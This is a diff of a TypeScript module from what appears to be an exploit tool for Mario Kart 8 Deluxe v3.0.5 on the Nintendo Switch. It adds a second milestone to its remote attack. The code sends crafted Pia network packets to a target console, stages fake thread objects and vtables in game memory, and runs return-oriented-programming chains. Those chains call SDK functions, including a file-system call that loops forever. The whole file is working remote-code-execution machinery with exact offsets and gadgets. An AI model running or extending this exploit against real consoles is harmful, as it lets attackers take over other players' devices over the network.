@@ -1,42 +1,45 @@
 /**
- * MK8DX v3.0.5 thread/ROP bridge prototype (static C-off derivation).
+ * MK8DX v3.0.5 thread/ROP bridge prototype — milestone 2.
  *
- * Milestone 1: use the existing clean-return V3-A/V3-B primitives to create
- * and start one game worker thread through the one-argument main wrapper
- * `main+0x573a90` (v3.0.5 `TaskThread::start`-style helper), then hijack the
- * new thread's vtable callback to the SDK context-restore gadget and run a
- * staged ROP chain in writable main scratch.
+ * Milestone 2 adds two capabilities on top of the one-shot worker thread:
+ *   1. a safe two-argument native FS call primitive, and
+ *   2. a persistent worker loop that repeatedly re-enters through the SDK
+ *      context-restore gadget.
  *
- * Why this wrapper (main_305_unpacked.nso, C-off):
- *   0x573a90 takes only x0 = object pointer in scratch and internally calls
- *   `nn::os::CreateThread(ThreadType*, entry=main+0x573728, arg=obj,
- *   stack, stack_size, priority)` using fields from the object:
- *     obj+0x20 = NUL-terminated thread-name string pointer
- *     obj+0x30 = pointer to small "stack meta" struct S:
- *                  S+0x00 = ThreadType allocation slot (0 -> allocate)
- *                  S+0x08 = stack pointer (non-zero -> skip stack allocation)
- *                  S+0x10 = byte cleared by the launcher
- *     obj+0x40 = thread priority (w5)
- *     obj+0x48 = stack size
- *     obj+0x54 = w6; 0x80000000 selects the 6-arg CreateThread overload
- *   On success it calls StartThread and the new thread entry (0x573728)
- *   invokes the object virtual method at [vtable+0x10] with x0 = obj.
+ * Worker chain (all C-off against main_305_unpacked.nso / sdk_unpacked.nso):
+ *   launcher main+0x573a90 -> CreateThread/StartThread(entry=main+0x573728,
+ *     arg=obj) -> entry calls vtable[+0x10](obj) -> sdk+0x39cc5c restore-context
+ *     with obj as context:
+ *       1. callGadget(sdk+0x39a068) invokes nn::fs::GetEntryType(sdk+0x4ff30)
+ *          with x0=fsOut and x1=fsPath ("/") — x1 is loaded by restore-context,
+ *          x0 is set by the call gadget from x19.
+ *       2. callGadget invokes nn::err::ShowApplicationError(appError) as the
+ *          visible smoke-test proof that the FS call returned normally.
+ *       3. callGadget invokes restore-context with loopContext; the loop
+ *          context points SP/PC at loopRop and restores x1=fsPath,
+ *          x19=fsOut, x20=GetEntryType.
+ *       4. Persistent loop: GetEntryType(fsOut, "/") -> SleepThread(10 ms) ->
+ *          restore-context(loopContext) -> repeat forever (paced, cooperative).
  *
- * We stage obj+0x00 = fake vtable in scratch with vtable+0x10 =
- * sdk+0x39cc5c (context restore: loads x2..x30/d0..d31/SP/PC from the object
- * and returns to [obj+0x100] with SP=[obj+0xf8]).  That gives us a ROP stack
- * in scratch with no W^X shellcode:
- *   1. storeX20 gadget writes a marker qword on the worker thread.
- *   2. SDK call gadget calls nn::err::ShowApplicationError(APP_ERR) on the
- *      worker thread (visible proof; update thread was already returned
- *      cleanly by the V3-B packet).
- *   3. If the Error applet is dismissed, the worker calls SleepThread(INT64_MAX)
- *      and then parks as a fallback.
+ * Two context objects are used so the one-shot smoke path can transition into
+ * a different persistent loop program without the host having to patch
+ * anything after launch.
  *
- * All offsets are v3.0.5 (main_305_unpacked.nso) / byte-identical SDK.  The
- * v3.0.4 layout differs by +0x18 in this code region, so this prototype fails
- * closed for profiles other than 3.0.5.  Pure packet builders; the sender
- * performs network I/O.
+ * Stack-direction rule: normal callees grow SP downward.  Both ROP chains
+ * (smokeRop at the bottom of the staged data, loopRop immediately above it)
+ * sit BELOW all staged object/context/APP_ERR/path/fsOut data, so callee
+ * stack growth cannot overwrite anything still needed after a call.  The
+ * zero run main+0x129a943..main+0x129d000 gives ~0x192d bytes of safe
+ * downward stack below the smoke GetEntryType call SP (main+0x129c270).
+ *
+ * The worker thread's own CreateThread stack is allocated by the game
+ * allocator via main+0x573a90 (S[0]=0, S[8]=0; Pia init clears the
+ * 0x13406a8 flag that would skip the stack allocation).
+ *
+ * v3.0.5-only: main+0x573a90 main-code offsets shift on v3.0.4 by -0x18 and
+ * are unverified there.  The caller passes a runtime profile so the Switch 2
+ * BC sdk_base delta (currently +0xf3e0000 on fw 23.5.0; calibrate for 23.0.1)
+ * is applied automatically to every SDK target.
  */
 
 import { MAX_DISPLAY_TEXT_BYTES, SURVIVABLE_PACKET_GAP_MS } from "../../core/constants.ts";
@@ -74,47 +77,47 @@ export const V305_BRIDGE_SDK_OFFSETS = {
   parkLoop: 0x23794,
   /** nn::err::ShowApplicationError(ApplicationErrorArg const&). */
   showApplicationError: 0x11a770,
-  /** nn::os::SleepThread(nn::TimeSpan). */
-  sleepThread: 0x904f8
+  /** nn::os::SleepThread(nn::TimeSpan) — pacing for the persistent loop. */
+  sleepThread: 0x904f8,
+  /** nn::fs::GetEntryType(DirectoryEntryType*, const char*). */
+  getEntryType: 0x4ff30
 } as const;
 
 /**
  * Scratch layout relative to main+0x129b000.  The verified zero run is
- * main+0x129a943..main+0x129d000 (0x26bd bytes); the bridge uses
- * main+0x129b000..main+0x129d000 plus the zero slack below it as the
- * downward-growing worker call stack:
- *   [0x13a0,0x1400) staged worker ROP chain (frames read upward from SP)
- *   [0x1400,0x1c40) ApplicationErrorArg message/code stores (<=36-byte budget)
- *   [0x1c40,0x1e50) fake thread object + context-restore slots (0x210 bytes)
- *   [0x1e60,0x1e78) fake vtable (only +0x10 populated)
- *   [0x1e80,0x1e88) NUL-terminated thread name "mk8dxbr"
- *   [0x1ec0,0x1ed1) stack meta S (S[0]=ThreadType slot, S[8]=stack slot, S[0x10] byte)
- *   [0x1ef8,0x1f00) worker marker qword target
- *
- * Important stack-direction rule: normal callees called from the worker ROP
- * chain (ShowApplicationError) grow SP downward from ROP+0x20, so the staged
- * object/APP_ERR data sits ABOVE the ROP frames and is never overwritten.
- * The worker thread's own CreateThread stack is allocated by the game
- * allocator via main+0x573a90 (S[0]=0, S[8]=0; Pia init clears the
- * 0x13406a8 flag that would skip the stack allocation), leaving the whole
- * zero run available as safe downward stack space (~0x1a7d bytes below the
- * ROP call SP, from main+0x129c3c0 down to the zero-run start main+0x129a943).
+ * main+0x129a943..main+0x129d000 (0x26bd bytes); the bridge stages data in
+ * the upper part of main+0x129b000..main+0x129d000:
+ *   [0x1270,0x12d0) one-shot smoke ROP chain (GetEntryType -> ShowApp -> restore loop)
+ *   [0x12d0,0x1330) persistent loop ROP chain (GetEntryType -> Sleep -> restore loop)
+ *   [0x1330,0x1b70) ApplicationErrorArg message/code stores (<=36-byte budget)
+ *   [0x1b70,0x1d80) fake thread object / initial context (0x210 bytes)
+ *   [0x1d80,0x1f90) persistent loop context (0x210 bytes)
+ *   [0x1f90,0x1fa8) fake vtable (only +0x10 populated)
+ *   [0x1fa8,0x1fb0) NUL-terminated thread name "mk8dxbr"
+ *   [0x1fb0,0x1fc8) stack meta S (S[0]=ThreadType slot, S[8]=stack slot, S[0x10] byte)
+ *   [0x1fc8,0x1fd0) NUL-terminated smoke-test FS path "/"
+ *   [0x1fd0,0x1fd8) DirectoryEntryType output slot for GetEntryType
  */
 export const V305_BRIDGE_LAYOUT = {
-  ropStack: 0x13a0,
-  appError: 0x1400,
-  object: 0x1c40,
-  vtable: 0x1e60,
-  threadName: 0x1e80,
-  stackMeta: 0x1ec0,
-  marker: 0x1ef8,
+  smokeRop: 0x1270,
+  loopRop: 0x12d0,
+  appError: 0x1330,
+  object: 0x1b70,
+  loopContext: 0x1d80,
+  vtable: 0x1f90,
+  threadName: 0x1fa8,
+  stackMeta: 0x1fb0,
+  fsPath: 0x1fc8,
+  fsOut: 0x1fd0,
   windowSize: 0x2000
 } as const;
 
-/** Byte offsets inside the fake thread object / restore context at layout.object. */
+/** Byte offsets inside the initial context / fake thread object at layout.object. */
 export const V305_BRIDGE_OBJECT_OFFSETS = {
-  /** Fake vtable pointer, also new x0 after restore. */
+  /** Fake vtable pointer, also new x0 after restore (unused by call gadget). */
   vtable: 0x00,
+  /** Restore-context x1 = FS path pointer for GetEntryType (also unused by launcher). */
+  x1: 0x08,
   /** Thread name pointer (also new x4 after restore). */
   threadName: 0x20,
   /** Stack meta S pointer (also new x6 after restore). */
@@ -125,38 +128,59 @@ export const V305_BRIDGE_OBJECT_OFFSETS = {
   stackSize: 0x48,
   /** Qword whose high 32 bits (+0x54) select the 6-arg CreateThread overload. */
   coreArg: 0x50,
-  /** Context-restore x19 = marker destination address. */
+  /** Context-restore x19 = GetEntryType DirectoryEntryType output pointer. */
   x19: 0x98,
-  /** Context-restore x20 = marker value. */
+  /** Context-restore x20 = GetEntryType function pointer. */
   x20: 0xa0,
-  /** Context-restore SP = staged worker ROP stack address. */
+  /** Context-restore SP. */
   sp: 0xf8,
-  /** Context-restore PC = first worker gadget (storeX20). */
+  /** Context-restore PC. */
   pc: 0x100,
   /** Size of the context image read by the SDK restore gadget (through d31). */
   contextBytes: 0x210
 } as const;
 
-/** Qword offsets inside the staged worker ROP stack at layout.ropStack. */
+/** Byte offsets inside the persistent loop context at layout.loopContext. */
+export const V305_BRIDGE_LOOP_CONTEXT_OFFSETS = {
+  x1: 0x08,
+  x19: 0x98,
+  x20: 0xa0,
+  sp: 0xf8,
+  pc: 0x100
+} as const;
+
+/** Qword offsets inside the staged ROP chains. */
 export const V305_BRIDGE_ROP_OFFSETS = {
-  /** Frame consumed by storeX20 getting x20=ShowApplicationError, x19=APP_ERR, x30=callGadget. */
-  storeFrameX20: 0x00,
-  storeFrameX19: 0x08,
-  storeFrameX30: 0x18,
-  /** Frame consumed by the first call gadget if ShowApplicationError returns. */
-  callFrameX20: 0x20,
-  callFrameX19: 0x28,
-  callFrameX30: 0x38,
-  /** Fallback return after SleepThread if it ever returns. */
-  fallbackX30: 0x58
+  /** Frame consumed by callGadget after GetEntryType returns (smoke path). */
+  smokeAfterFsX20: 0x00,
+  smokeAfterFsX19: 0x08,
+  smokeAfterFsX30: 0x18,
+  /** Frame consumed by callGadget after ShowApplicationError returns. */
+  smokeAfterShowX20: 0x20,
+  smokeAfterShowX19: 0x28,
+  smokeAfterShowX30: 0x38,
+  /** Frame consumed by callGadget after loop GetEntryType returns. */
+  loopAfterFsX20: 0x00,
+  loopAfterFsX19: 0x08,
+  loopAfterFsX30: 0x18,
+  /** Frame consumed by callGadget after SleepThread returns. */
+  loopAfterSleepX20: 0x20,
+  loopAfterSleepX19: 0x28,
+  loopAfterSleepX30: 0x38
 } as const;
 
 export const V305_BRIDGE_THREAD_NAME = "mk8dxbr";
 export const V305_BRIDGE_THREAD_NAME_QWORD = Buffer.from(`${V305_BRIDGE_THREAD_NAME}\0`, "ascii").readBigUInt64LE(0);
-export const V305_BRIDGE_MARKER_VALUE = Buffer.from("MK8DXBRG", "ascii").readBigUInt64LE(0);
+export const V305_BRIDGE_FS_SMOKE_PATH = "/";
+export const V305_BRIDGE_FS_SMOKE_PATH_QWORD = (() => {
+  const bytes = Buffer.alloc(8);
+  bytes.write(V305_BRIDGE_FS_SMOKE_PATH, 0, "ascii");
+  return bytes.readBigUInt64LE(0);
+})();
 export const V305_BRIDGE_PRIORITY = 0x10;
 export const V305_BRIDGE_THREAD_STACK_SIZE = 0x4000;
-export const V305_BRIDGE_SLEEP_NS = 0x7fffffffffffffffn;
+/** 10 ms pacing between persistent GetEntryType iterations (100 Hz). */
+export const V305_BRIDGE_LOOP_SLEEP_NS = 10_000_000n;
 /** High 32 bits of the qword at obj+0x50 are w6 at obj+0x54 = 0x80000000. */
 export const V305_BRIDGE_CORE_QWORD = 0x8000000000000000n;
 
@@ -179,21 +203,24 @@ export interface V305BridgePlan {
   sdkBase: bigint;
   scratchRelative: bigint;
   scratchAbs: bigint;
+  smokeRopAbs: bigint;
+  loopRopAbs: bigint;
   appErrorAbs: bigint;
   objectAbs: bigint;
+  loopContextAbs: bigint;
   vtableAbs: bigint;
   threadNameAbs: bigint;
   stackMetaAbs: bigint;
-  markerAbs: bigint;
-  ropStackAbs: bigint;
+  fsPathAbs: bigint;
+  fsOutAbs: bigint;
   threadStackSize: number;
   threadLauncherAbs: bigint;
-  storeGadgetAbs: bigint;
   restoreContextAbs: bigint;
   callGadgetAbs: bigint;
   parkLoopAbs: bigint;
   showApplicationErrorAbs: bigint;
   sleepThreadAbs: bigint;
+  getEntryTypeAbs: bigint;
   appErrorStores: Array<{ offset: number; value: bigint }>;
   writes: V305BridgeWrite[];
   stagingPackets: Buffer[];
@@ -203,10 +230,10 @@ export interface V305BridgePlan {
 }
 
 /**
- * Build the complete pure v3.0.5 thread-bridge plan: V3-A qword staging
- * packets for ApplicationErrorArg + fake object/context + fake vtable +
- * thread name + stack meta + worker ROP chain, followed by the V3-B packet
- * that calls main+0x573a90(objectAbs).
+ * Build the complete pure v3.0.5 milestone-2 plan: V3-A qword staging packets
+ * for ApplicationErrorArg + fake object/contexts/vtable + thread name + stack
+ * meta + FS smoke path/output + smoke/loop ROP chains, followed by the V3-B
+ * packet that calls main+0x573a90(objectAbs).
  */
 export function buildV305BridgePlan(
   text: string,
@@ -263,19 +290,21 @@ export function buildV305BridgePlan(
     return scratchAbs + BigInt(layoutOffset);
   };
 
+  const smokeRopAbs = atLayout(V305_BRIDGE_LAYOUT.smokeRop);
+  const loopRopAbs = atLayout(V305_BRIDGE_LAYOUT.loopRop);
   const appErrorAbs = atLayout(V305_BRIDGE_LAYOUT.appError);
   const objectAbs = atLayout(V305_BRIDGE_LAYOUT.object);
+  const loopContextAbs = atLayout(V305_BRIDGE_LAYOUT.loopContext);
   const vtableAbs = atLayout(V305_BRIDGE_LAYOUT.vtable);
   const threadNameAbs = atLayout(V305_BRIDGE_LAYOUT.threadName);
   const stackMetaAbs = atLayout(V305_BRIDGE_LAYOUT.stackMeta);
-  const markerAbs = atLayout(V305_BRIDGE_LAYOUT.marker);
-  const ropStackAbs = atLayout(V305_BRIDGE_LAYOUT.ropStack);
+  const fsPathAbs = atLayout(V305_BRIDGE_LAYOUT.fsPath);
+  const fsOutAbs = atLayout(V305_BRIDGE_LAYOUT.fsOut);
 
   const threadLauncherAbs = checkU64(
     mainBase + BigInt(V305_BRIDGE_MAIN_OFFSETS.threadLauncher),
     "v3.0.5 thread launcher"
   );
-  const storeGadgetAbs = checkU64(mainBase + BigInt(V305_BRIDGE_MAIN_OFFSETS.storeX20), "v3.0.5 storeX20 gadget");
   const restoreContextAbs = checkU64(
     sdkBase + BigInt(V305_BRIDGE_SDK_OFFSETS.restoreContext),
     "v3.0.5 restore-context gadget"
@@ -289,6 +318,10 @@ export function buildV305BridgePlan(
   const sleepThreadAbs = checkU64(
     sdkBase + BigInt(V305_BRIDGE_SDK_OFFSETS.sleepThread),
     "v3.0.5 SleepThread"
+  );
+  const getEntryTypeAbs = checkU64(
+    sdkBase + BigInt(V305_BRIDGE_SDK_OFFSETS.getEntryType),
+    "v3.0.5 GetEntryType"
   );
 
   const writes: V305BridgeWrite[] = [];
@@ -311,7 +344,14 @@ export function buildV305BridgePlan(
     });
   };
 
-  // 1) ApplicationErrorArg words for the worker-thread ShowApplicationError.
+  const ropWrite = (
+    chainBase: number,
+    frameOffset: number,
+    value: bigint,
+    label: string
+  ): void => pushWrite(chainBase + frameOffset, value, label);
+
+  // 1) ApplicationErrorArg words for the worker-thread ShowApplicationError smoke test.
   for (const store of appErrorBuild.stores) {
     pushWrite(
       V305_BRIDGE_LAYOUT.appError + store.offset,
@@ -335,19 +375,94 @@ export function buildV305BridgePlan(
   pushWrite(V305_BRIDGE_LAYOUT.stackMeta + 0x00, 0n, "stackMeta[0]=ThreadType slot reset");
   pushWrite(V305_BRIDGE_LAYOUT.stackMeta + 0x08, 0n, "stackMeta[8]=stack slot reset (allocator path)");
 
-  // 5) Staged worker ROP chain.
-  const ropAt = (offset: number): number => V305_BRIDGE_LAYOUT.ropStack + offset;
-  pushWrite(ropAt(V305_BRIDGE_ROP_OFFSETS.storeFrameX20), showApplicationErrorAbs, "ROP frame0 x20=ShowApplicationError");
-  pushWrite(ropAt(V305_BRIDGE_ROP_OFFSETS.storeFrameX19), appErrorAbs, "ROP frame0 x19=ApplicationErrorArg");
-  pushWrite(ropAt(V305_BRIDGE_ROP_OFFSETS.storeFrameX30), callGadgetAbs, "ROP frame0 x30=call gadget");
-  pushWrite(ropAt(V305_BRIDGE_ROP_OFFSETS.callFrameX20), sleepThreadAbs, "ROP frame1 x20=SleepThread");
-  pushWrite(ropAt(V305_BRIDGE_ROP_OFFSETS.callFrameX19), V305_BRIDGE_SLEEP_NS, "ROP frame1 x19=INT64_MAX ns");
-  pushWrite(ropAt(V305_BRIDGE_ROP_OFFSETS.callFrameX30), callGadgetAbs, "ROP frame1 x30=call gadget");
-  pushWrite(ropAt(V305_BRIDGE_ROP_OFFSETS.fallbackX30), parkLoopAbs, "ROP fallback x30=park loop");
+  // 5) Smoke-test FS path and DirectoryEntryType output slot.
+  pushWrite(V305_BRIDGE_LAYOUT.fsPath, V305_BRIDGE_FS_SMOKE_PATH_QWORD, "fsPath='/'");
+  pushWrite(V305_BRIDGE_LAYOUT.fsOut, 0n, "fsOut reset");
 
-  // 6) Fake thread object + context-restore state.
+  // 6) One-shot smoke ROP chain at smokeRop:
+  //    initial callGadget invokes GetEntryType(fsOut, "/") using restore x1=path;
+  //    frame0 switches to ShowApplicationError(appError);
+  //    frame1 restores loopContext to enter the persistent loop.
+  ropWrite(
+    V305_BRIDGE_LAYOUT.smokeRop,
+    V305_BRIDGE_ROP_OFFSETS.smokeAfterFsX20,
+    showApplicationErrorAbs,
+    "smoke ROP after FS x20=ShowApplicationError"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.smokeRop,
+    V305_BRIDGE_ROP_OFFSETS.smokeAfterFsX19,
+    appErrorAbs,
+    "smoke ROP after FS x19=ApplicationErrorArg"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.smokeRop,
+    V305_BRIDGE_ROP_OFFSETS.smokeAfterFsX30,
+    callGadgetAbs,
+    "smoke ROP after FS x30=call gadget"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.smokeRop,
+    V305_BRIDGE_ROP_OFFSETS.smokeAfterShowX20,
+    restoreContextAbs,
+    "smoke ROP after ShowApp x20=restore-context"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.smokeRop,
+    V305_BRIDGE_ROP_OFFSETS.smokeAfterShowX19,
+    loopContextAbs,
+    "smoke ROP after ShowApp x19=loopContext"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.smokeRop,
+    V305_BRIDGE_ROP_OFFSETS.smokeAfterShowX30,
+    callGadgetAbs,
+    "smoke ROP after ShowApp x30=call gadget"
+  );
+
+  // 7) Persistent loop ROP chain at loopRop:
+  //    GetEntryType(fsOut, "/") -> SleepThread(10 ms) -> restore loopContext.
+  ropWrite(
+    V305_BRIDGE_LAYOUT.loopRop,
+    V305_BRIDGE_ROP_OFFSETS.loopAfterFsX20,
+    sleepThreadAbs,
+    "loop ROP after FS x20=SleepThread"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.loopRop,
+    V305_BRIDGE_ROP_OFFSETS.loopAfterFsX19,
+    V305_BRIDGE_LOOP_SLEEP_NS,
+    "loop ROP after FS x19=10 ms"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.loopRop,
+    V305_BRIDGE_ROP_OFFSETS.loopAfterFsX30,
+    callGadgetAbs,
+    "loop ROP after FS x30=call gadget"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.loopRop,
+    V305_BRIDGE_ROP_OFFSETS.loopAfterSleepX20,
+    restoreContextAbs,
+    "loop ROP after Sleep x20=restore-context"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.loopRop,
+    V305_BRIDGE_ROP_OFFSETS.loopAfterSleepX19,
+    loopContextAbs,
+    "loop ROP after Sleep x19=loopContext"
+  );
+  ropWrite(
+    V305_BRIDGE_LAYOUT.loopRop,
+    V305_BRIDGE_ROP_OFFSETS.loopAfterSleepX30,
+    callGadgetAbs,
+    "loop ROP after Sleep x30=call gadget"
+  );
+
+  // 8) Initial fake thread object + context-restore state.
   const obj = V305_BRIDGE_OBJECT_OFFSETS;
   pushWrite(V305_BRIDGE_LAYOUT.object + obj.vtable, vtableAbs, "object+0x00 vtable");
+  pushWrite(V305_BRIDGE_LAYOUT.object + obj.x1, fsPathAbs, "object+0x08 restore x1=fsPath");
   pushWrite(V305_BRIDGE_LAYOUT.object + obj.threadName, threadNameAbs, "object+0x20 thread name ptr");
   pushWrite(V305_BRIDGE_LAYOUT.object + obj.stackMeta, stackMetaAbs, "object+0x30 stack meta ptr");
   pushWrite(
@@ -361,10 +476,38 @@ export function buildV305BridgePlan(
     "object+0x48 stack size"
   );
   pushWrite(V305_BRIDGE_LAYOUT.object + obj.coreArg, V305_BRIDGE_CORE_QWORD, "object+0x54 w6=0x80000000");
-  pushWrite(V305_BRIDGE_LAYOUT.object + obj.x19, markerAbs, "object+0x98 restore x19=marker addr");
-  pushWrite(V305_BRIDGE_LAYOUT.object + obj.x20, V305_BRIDGE_MARKER_VALUE, "object+0xa0 restore x20=marker value");
-  pushWrite(V305_BRIDGE_LAYOUT.object + obj.sp, ropStackAbs, "object+0xf8 restore SP=ROP stack");
-  pushWrite(V305_BRIDGE_LAYOUT.object + obj.pc, storeGadgetAbs, "object+0x100 restore PC=storeX20");
+  pushWrite(V305_BRIDGE_LAYOUT.object + obj.x19, fsOutAbs, "object+0x98 restore x19=fsOut");
+  pushWrite(V305_BRIDGE_LAYOUT.object + obj.x20, getEntryTypeAbs, "object+0xa0 restore x20=GetEntryType");
+  pushWrite(V305_BRIDGE_LAYOUT.object + obj.sp, smokeRopAbs, "object+0xf8 restore SP=smokeRop");
+  pushWrite(V305_BRIDGE_LAYOUT.object + obj.pc, callGadgetAbs, "object+0x100 restore PC=call gadget");
+
+  // 9) Persistent loop context state.
+  const loopCtx = V305_BRIDGE_LOOP_CONTEXT_OFFSETS;
+  pushWrite(
+    V305_BRIDGE_LAYOUT.loopContext + loopCtx.x1,
+    fsPathAbs,
+    "loopContext+0x08 x1=fsPath"
+  );
+  pushWrite(
+    V305_BRIDGE_LAYOUT.loopContext + loopCtx.x19,
+    fsOutAbs,
+    "loopContext+0x98 x19=fsOut"
+  );
+  pushWrite(
+    V305_BRIDGE_LAYOUT.loopContext + loopCtx.x20,
+    getEntryTypeAbs,
+    "loopContext+0xa0 x20=GetEntryType"
+  );
+  pushWrite(
+    V305_BRIDGE_LAYOUT.loopContext + loopCtx.sp,
+    loopRopAbs,
+    "loopContext+0xf8 SP=loopRop"
+  );
+  pushWrite(
+    V305_BRIDGE_LAYOUT.loopContext + loopCtx.pc,
+    callGadgetAbs,
+    "loopContext+0x100 PC=call gadget"
+  );
 
   const threadLaunchResult = buildV304B1SurvivableCallPayload(
     mainBase,
@@ -380,21 +523,24 @@ export function buildV305BridgePlan(
     sdkBase,
     scratchRelative,
     scratchAbs,
+    smokeRopAbs,
+    loopRopAbs,
     appErrorAbs,
     objectAbs,
+    loopContextAbs,
     vtableAbs,
     threadNameAbs,
     stackMetaAbs,
-    markerAbs,
-    ropStackAbs,
+    fsPathAbs,
+    fsOutAbs,
     threadStackSize: V305_BRIDGE_THREAD_STACK_SIZE,
     threadLauncherAbs,
-    storeGadgetAbs,
     restoreContextAbs,
     callGadgetAbs,
     parkLoopAbs,
     showApplicationErrorAbs,
     sleepThreadAbs,
+    getEntryTypeAbs,
     appErrorStores: appErrorBuild.stores.map((store) => ({ offset: store.offset, value: store.value })),
     writes,
     stagingPackets: writes.map((write) => write.packet),
@@ -419,14 +565,17 @@ export interface V305BridgeSummary {
   stores: Array<{ offset: number; value: bigint }>;
   callResult: V304B1BuildResult;
   objectAbs?: bigint;
-  markerAbs?: bigint;
-  markerValue?: bigint;
-  ropStackAbs?: bigint;
+  loopContextAbs?: bigint;
+  fsPathAbs?: bigint;
+  fsOutAbs?: bigint;
+  smokeRopAbs?: bigint;
+  loopRopAbs?: bigint;
+  getEntryTypeAbs?: bigint;
 }
 
 /**
- * Send the bridge staging V3-A packets (one qword per packet with the
- * clean-return 100 ms gap) and finally the V3-B thread-launch packet.
+ * Send the milestone-2 bridge staging V3-A packets (one qword per packet with
+ * the clean-return 100 ms gap) and finally the V3-B thread-launch packet.
  */
 export async function sendV305ThreadBridgePackets(
   options: ResolvedExploitOptions,
@@ -439,23 +588,26 @@ export async function sendV305ThreadBridgePackets(
 ): Promise<V305BridgeSummary> {
   const plan = buildV305BridgePlan(options.text, mainBase, profile);
   logger.info(
-    `${stageLabel} v3.0.5 thread bridge: staging ${plan.writes.length} V3-A clean-write qwords at scratch ` +
-      `main+0x${plan.scratchRelative.toString(16)} (fits zero run main+0x129b000..+0x2000), then one V3-B call to ` +
+    `${stageLabel} v3.0.5 thread bridge milestone 2: staging ${plan.writes.length} V3-A clean-write qwords at scratch ` +
+      `main+0x${plan.scratchRelative.toString(16)} (zero run main+0x129b000..+0x2000), then one V3-B call to ` +
       `thread launcher main+0x${V305_BRIDGE_MAIN_OFFSETS.threadLauncher.toString(16)} with x0=` +
       `0x${plan.objectAbs.toString(16)}...`
   );
   logger.debug(
-    `${stageLabel} bridge addresses: rop=0x${plan.ropStackAbs.toString(16)} appErr=0x${plan.appErrorAbs.toString(16)} ` +
-      `obj=0x${plan.objectAbs.toString(16)} vtable=0x${plan.vtableAbs.toString(16)} ` +
-      `name=0x${plan.threadNameAbs.toString(16)} stackMeta=0x${plan.stackMetaAbs.toString(16)} ` +
-      `marker=0x${plan.markerAbs.toString(16)} workerStackSize=0x${plan.threadStackSize.toString(16)} ` +
+    `${stageLabel} bridge addresses: smokeRop=0x${plan.smokeRopAbs.toString(16)} ` +
+      `loopRop=0x${plan.loopRopAbs.toString(16)} appErr=0x${plan.appErrorAbs.toString(16)} ` +
+      `obj=0x${plan.objectAbs.toString(16)} loopCtx=0x${plan.loopContextAbs.toString(16)} ` +
+      `vtable=0x${plan.vtableAbs.toString(16)} name=0x${plan.threadNameAbs.toString(16)} ` +
+      `stackMeta=0x${plan.stackMetaAbs.toString(16)} fsPath=0x${plan.fsPathAbs.toString(16)} ` +
+      `fsOut=0x${plan.fsOutAbs.toString(16)} workerStackSize=0x${plan.threadStackSize.toString(16)} ` +
       `sdkBase=0x${plan.sdkBase.toString(16)}`
   );
   logger.debug(
-    `${stageLabel} bridge worker chain: marker=0x${V305_BRIDGE_MARKER_VALUE.toString(16)} at ` +
-      `0x${plan.markerAbs.toString(16)}; restoreContext=0x${plan.restoreContextAbs.toString(16)}; ` +
-      `storeX20=0x${plan.storeGadgetAbs.toString(16)}; ShowApplicationError=0x${plan.showApplicationErrorAbs.toString(16)}; ` +
-      `callGadget=0x${plan.callGadgetAbs.toString(16)}; SleepThread=0x${plan.sleepThreadAbs.toString(16)}`
+    `${stageLabel} bridge worker chain: GetEntryType=0x${plan.getEntryTypeAbs.toString(16)}(` +
+      `fsOut, ${JSON.stringify(V305_BRIDGE_FS_SMOKE_PATH)}); ShowApplicationError=` +
+      `0x${plan.showApplicationErrorAbs.toString(16)}; restoreContext=0x${plan.restoreContextAbs.toString(16)}; ` +
+      `callGadget=0x${plan.callGadgetAbs.toString(16)}; SleepThread=0x${plan.sleepThreadAbs.toString(16)} ` +
+      `(pacing=${V305_BRIDGE_LOOP_SLEEP_NS.toString()} ns)`
   );
 
   for (let i = 0; i < plan.writes.length; i += 1) {
@@ -475,9 +627,10 @@ export async function sendV305ThreadBridgePackets(
     `${stageLabel} Sent V3-B thread-launch B-1 packet from ${socketB.boundAddress()} to ` +
       `${options.targetHost}:${options.piaPort} (raw=0x${plan.threadLaunchPacket.length.toString(16)}): ` +
       `main+0x${V305_BRIDGE_MAIN_OFFSETS.threadLauncher.toString(16)}(obj=0x${plan.objectAbs.toString(16)}). ` +
-      `Success criterion: a new worker thread restores context from scratch and displays the Error applet with ` +
-      `${JSON.stringify(options.text)}; the Pia update thread returns cleanly, and after applet dismissal the worker ` +
-      "sleeps (game UI remains alive)."
+      `Success criterion: worker thread calls nn::fs::GetEntryType(&out, "/") once, then displays the Error applet ` +
+      `with ${JSON.stringify(options.text)}; after dismissal it enters the persistent GetEntryType + ` +
+      `${V305_BRIDGE_LOOP_SLEEP_NS.toString()} ns SleepThread loop (~100 Hz) while the game UI stays responsive. ` +
+      "The worker loop runs until the game exits."
   );
   await delayFn(options.waitMs);
 
@@ -496,8 +649,11 @@ export async function sendV305ThreadBridgePackets(
     stores: plan.writes.map((write) => ({ offset: write.layoutOffset, value: write.value })),
     callResult: plan.threadLaunchResult,
     objectAbs: plan.objectAbs,
-    markerAbs: plan.markerAbs,
-    markerValue: V305_BRIDGE_MARKER_VALUE,
-    ropStackAbs: plan.ropStackAbs
+    loopContextAbs: plan.loopContextAbs,
+    fsPathAbs: plan.fsPathAbs,
+    fsOutAbs: plan.fsOutAbs,
+    smokeRopAbs: plan.smokeRopAbs,
+    loopRopAbs: plan.loopRopAbs,
+    getEntryTypeAbs: plan.getEntryTypeAbs
   };
 }
